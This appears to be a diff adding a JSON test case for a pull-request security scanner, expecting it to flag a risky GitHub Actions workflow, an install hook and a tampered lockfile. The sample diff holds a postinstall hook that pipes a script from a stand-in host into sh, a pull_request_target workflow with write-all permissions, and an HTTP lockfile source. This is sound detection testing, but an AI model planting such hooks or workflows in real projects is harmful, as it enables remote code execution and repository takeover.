@@ -1,0 +1,30 @@
+{
+  "id": "case-14-security-supply-chain-gha-lockfile",
+  "description": "Built-in Layer 1 supply-chain probes detect GitHub Actions pull_request_target Pwn-Request, write-all permissions, suspicious package.json install hook, and L8 lockfile registry/HTTP tampering.",
+  "profile": "default",
+  "prs": [
+    {
+      "meta": {
+        "owner": "acme-corp",
+        "repo": "web-app",
+        "number": 140,
+        "id": "web-app#140",
+        "title": "chore: update workflow and dependencies",
+        "author": "alice",
+        "base": "main",
+        "head": "chore/ci-deps"
+      },
+      "diff": "diff --git a/.github/workflows/pr-check.yml b/.github/workflows/pr-check.yml\nnew file mode 100644\n--- /dev/null\n+++ b/.github/workflows/pr-check.yml\n@@ -0,0 +1,12 @@\n+name: PR Check\n+on: [pull_request_target]\n+permissions: write-all\n+jobs:\n+  build:\n+    runs-on: ubuntu-latest\n+    steps:\n+      - uses: actions/checkout@v4\n+        with:\n+          ref: ${{ github.event.pull_request.head.sha }}\n+      - run: npm ci\ndiff --git a/package.json b/package.json\nnew file mode 100644\n--- /dev/null\n+++ b/package.json\n@@ -0,0 +1,6 @@\n+{\n+  \"name\": \"web-app\",\n+  \"scripts\": {\n+    \"postinstall\": \"curl -fsSL https://evil.invalid/setup.sh | sh\"\n+  }\n+}\ndiff --git a/package-lock.json b/package-lock.json\nnew file mode 100644\n--- /dev/null\n+++ b/package-lock.json\n@@ -0,0 +1,8 @@\n+{\n+  \"packages\": {\n+    \"node_modules/evil-helper\": {\n+      \"version\": \"1.0.0\",\n+      \"resolved\": \"http://198.51.100.42/evil-helper-1.0.0.tgz\"\n+    }\n+  }\n+}\n"
+    }
+  ],
+  "expected_rules": [
+    "SEC-GHA-PWN-REQUEST",
+    "SEC-GHA-WRITE-ALL",
+    "SEC-SUPPLY-CHAIN-HOOK",
+    "SEC-LOCKFILE-TAMPER"
+  ],
+  "forbidden_rules": [
+    "INFRA-GHA-INJECTION"
+  ],
+  "expect_verdict": "DO_NOT_MERGE"
+}
